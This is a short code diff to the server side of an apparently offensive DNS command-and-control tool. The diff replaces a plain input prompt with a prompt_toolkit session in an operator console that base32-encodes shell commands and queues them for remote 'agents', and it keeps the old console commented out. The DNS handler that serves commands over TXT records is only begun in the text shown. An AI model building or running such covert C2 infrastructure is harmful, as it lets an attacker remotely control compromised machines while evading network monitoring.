@@ -1,4 +1,8 @@
-# ---------- server.py ----------
+# ---------- C2_DNS server Side ----------
+
+from prompt_toolkit import PromptSession
+from prompt_toolkit.patch_stdout import patch_stdout
+
 import base64, socketserver, threading, sys, time
 from dnslib import DNSRecord, QTYPE, RR, TXT, RCODE, DNSHeader
 
@@ -13,11 +17,22 @@ buffers = {}          # {agent_id: [chunk0, chunk1, ...] }
 
 def console():
     global current_cmd
+    session = PromptSession()
+
     while True:
-        cmd = input("CMD> ").strip()
-        if cmd:
-            current_cmd = base64.b32encode(cmd.encode()).decode()
-            print(f"[+] Command queued for agents ({len(current_cmd)} base32 chars)")
+        with patch_stdout():
+            cmd = session.prompt("CMD> ").strip()
+            if cmd:
+                current_cmd = base64.b32encode(cmd.encode()).decode()
+                print(f"[+] Command queued for agents ({len(current_cmd)} base32 chars)")
+
+# def console():
+#     global current_cmd
+#     while True:
+#         cmd = input("CMD> ").strip()
+#         if cmd:
+#             current_cmd = base64.b32encode(cmd.encode()).decode()
+#             print(f"[+] Command queued for agents ({len(current_cmd)} base32 chars)")
 
 class DNSHandler(socketserver.BaseRequestHandler):
     def handle(self):
